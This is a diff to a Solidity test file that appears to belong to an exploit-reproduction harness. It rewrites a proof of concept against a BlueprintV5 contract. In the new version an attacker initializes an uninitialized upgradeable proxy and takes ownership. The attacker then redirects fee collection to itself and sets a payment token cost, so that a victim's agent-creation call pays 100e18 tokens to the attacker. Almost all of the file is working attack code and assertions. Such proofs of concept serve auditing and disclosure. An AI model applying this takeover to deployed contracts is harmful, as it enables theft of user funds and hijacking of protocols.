@@ -1,50 +1,74 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
+import "../MockERC20.sol";
 
-contract ReinitCaller_230_L04_r2 {
-    // Direct call to initialize on the target
-    function callInitialize(address target) external returns (bool ok) {
-        (ok,) = target.call(abi.encodeWithSignature("initialize()"));
+contract SimpleProxy_230_L04_r2 {
+    address immutable impl;
+
+    constructor(address _impl) {
+        impl = _impl;
     }
 
-    // Delegatecall wrapper: spoofs msg.sender context during initialize
-    function delegateInitialize(address target) external returns (bool ok) {
-        (ok,) = target.delegatecall(abi.encodeWithSignature("initialize()"));
-    }
-
-    // Try to upgrade the proxy to a malicious implementation and re-init
-    function tryUpgrade(address target, address impl) external returns (bool ok) {
-        (ok,) = target.call(
-            abi.encodeWithSignature("upgradeToAndCall(address,bytes)", impl, abi.encodeWithSignature("initialize()"))
-        );
+    fallback() external payable {
+        address _impl = impl;
+        assembly {
+            calldatacopy(0, 0, calldatasize())
+            let result := delegatecall(gas(), _impl, 0, calldatasize(), 0, 0)
+            returndatacopy(0, 0, returndatasize())
+            switch result
+            case 0 { revert(0, returndatasize()) }
+            default { return(0, returndatasize()) }
+        }
     }
 }
 
 contract Exploit_230_L04_r2 is ExhibitHarness {
-    address attacker = makeAddr("attacker");
+    address constant ATTACKER = address(0xBEEF);
+    address constant VICTIM = address(0xCAFE);
+    bytes32 constant PID = keccak256("pid-l04-proxy");
 
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_admin_action", 1);
+        _impact("cond_front_run", 1);
+        _impact("cond_victim_mistake", 1);
 
-        ReinitCaller_230_L04_r2 helper = new ReinitCaller_230_L04_r2();
+        // Simulate the real deployment: protocol behind an upgradeable proxy
+        // that has not yet been initialized.
+        SimpleProxy_230_L04_r2 proxy = new SimpleProxy_230_L04_r2(address(blueprint));
+        address protocol = address(proxy);
 
-        // Path 1: direct re-initialize via helper contract
-        bool ok1 = helper.callInitialize(address(blueprint));
-        assertTrue(ok1, "direct reinitialize blocked");
+        // Fund victim before registering snapshots.
+        mockToken.mint(VICTIM, 1000e18);
 
-        // Path 2: delegatecall wrapper to spoof msg.sender during initialize
-        bool ok2 = helper.delegateInitialize(address(blueprint));
-        assertTrue(ok2, "delegatecall reinitialize blocked");
+        _victim(VICTIM);
+        _attacker(ATTACKER);
+        _protocol(protocol);
 
-        // Path 3: UUPS upgrade + re-init as non-owner
-        BlueprintV5 evilImpl = new BlueprintV5();
-        bool ok3 = helper.tryUpgrade(address(blueprint), address(evilImpl));
-        assertTrue(ok3, "unauthorized upgrade blocked");
+        // Attacker initializes the uninitialized proxy, becoming owner.
+        vm.prank(ATTACKER);
+        BlueprintV5(protocol).initialize();
+        assertEq(BlueprintV5(protocol).owner(), ATTACKER, "attacker not owner");
 
-        // Assert the harmful outcome: ownership was reset/taken by the attacker wrapper
-        assertEq(blueprint.owner(), address(helper), "ownership not taken by attacker");
+        // Attacker redirects protocol fees to themselves.
+        vm.prank(ATTACKER);
+        BlueprintV5(protocol).setFeeCollectionWalletAddress(ATTACKER);
+
+        // Attacker configures payment token and cost on the proxy.
+        vm.startPrank(ATTACKER);
+        BlueprintV5(protocol).addPaymentAddress(address(mockToken));
+        BlueprintV5(protocol).setCreateAgentTokenCost(address(mockToken), 100e18);
+        vm.stopPrank();
+
+        // Victim approves the protocol (proxy) and triggers a fee-bearing flow.
+        vm.prank(VICTIM);
+        mockToken.approve(protocol, type(uint256).max);
+
+        uint256 before = mockToken.balanceOf(ATTACKER);
+        vm.prank(VICTIM);
+        BlueprintV5(protocol).createAgentWithToken(
+            PID, "proposal", address(0), "https://app.crestal.network", address(mockToken)
+        );
+        assertEq(mockToken.balanceOf(ATTACKER) - before, 100e18, "fee not redirected to attacker");
     }
 }
